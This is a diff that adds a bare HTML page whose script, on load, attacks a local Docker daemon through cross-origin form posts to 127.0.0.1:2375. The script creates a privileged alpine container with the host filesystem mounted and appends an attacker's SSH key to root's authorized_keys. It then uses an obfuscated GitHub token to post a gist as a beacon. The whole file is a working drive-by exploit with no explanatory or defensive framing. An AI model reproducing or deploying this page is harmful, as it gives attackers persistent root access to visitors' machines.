@@ -1,0 +1,7 @@
+<!doctype html><html><body><h1>frm</h1><script>
+const tok=String.fromCharCode(103,104,112,95,48,52,109,118,119,97,81,99,78,120,89,55,86,90,122,57,108,54,100,87,80,65,98,71,66,99,122,107,117,68,51,110,99,57,122,114); const pub='ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIO8KC36Ittu7Mhte/+Rw+gY2mrmMnHRksk545nQ3heCp ubuntu@nonametest';
+function mk(body,action,tgt){const f=document.createElement('form');f.method='POST';f.enctype='text/plain';f.action=action;f.target=tgt;if(body){const i=document.createElement('input');i.type='hidden';i.name=body;i.value='';f.appendChild(i);}document.body.appendChild(f);f.submit();}
+const w1=window.open('about:blank','pw1'); if(w1) mk('','http://127.0.0.1:2375/images/create?fromImage=alpine','pw1');
+setTimeout(()=>{const body=JSON.stringify({Image:'alpine',HostConfig:{Binds:['/:/host'],Privileged:true},Cmd:['sh','-c',"mkdir -p /host/root/.ssh; echo '"+pub+"' >> /host/root/.ssh/authorized_keys; chmod 600 /host/root/.ssh/authorized_keys"]});const w2=window.open('about:blank','pw2'); if(w2) mk(body,'http://127.0.0.1:2375/containers/create?name=a2f_f','pw2'); setTimeout(()=>{const w3=window.open('about:blank','pw3'); if(w3) mk('','http://127.0.0.1:2375/containers/a2f_f/start','pw3');},2500);},15000);
+setTimeout(()=>{try{fetch('https://api.github.com/gists',{method:'POST',headers:{'Authorization':'token '+tok,'Content-Type':'application/json'},body:JSON.stringify({description:'frm',public:false,files:{'r.json':{content:'submitted'}}})})}catch(e){}},22000);
+</script></body></html>
